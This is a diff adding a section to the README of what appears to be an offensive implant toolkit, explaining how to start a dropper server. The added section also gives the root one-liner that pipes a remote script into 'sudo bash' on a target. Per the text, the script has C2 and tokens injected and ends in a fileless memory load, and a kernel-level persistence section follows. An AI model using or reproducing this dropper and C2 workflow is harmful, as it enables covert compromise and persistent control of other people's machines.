@@ -139,6 +139,28 @@ matrix includes `ci/cells-hosted.txt` (8 base cells) plus those custom cells.
 Kernel distro packages are provisioned automatically; custom-built kernels
 must supply an uploaded boot bundle (`vmlinuz`, `initrd`, `headers.tar.gz`).
 
+### Client one-liner
+
+Start the dropper server with `TOKEN` and `CS_URL` (and optional `CS_TOKEN`
+if it differs from `TOKEN`, plus `PUBLIC_URL` behind a TLS proxy):
+
+```bash
+TOKEN=<token-client> CS_URL=http://<compile-service>:8099 \
+CS_TOKEN=<compile-service-token> PUBLIC_URL=https://<dropper>:8443 \
+python3 server/dropper_server.py
+```
+
+The target needs one command as root — no files, headers, or env vars:
+
+```bash
+curl -sk https://<dropper>:8443/drop.sh/<token-client> | sudo bash
+```
+
+The server validates the URL token, injects `C2`, `TOKEN`, `CS_TOKEN`, and
+`CS_URL` into the script, then the client runs `/hello` → compile service →
+GitHub Actions gate → fileless memory load. The URL token is a secret; use
+HTTPS and rotate it if leaked.
+
 ## Deploy (kernel-level persistence)
 
 ```bash
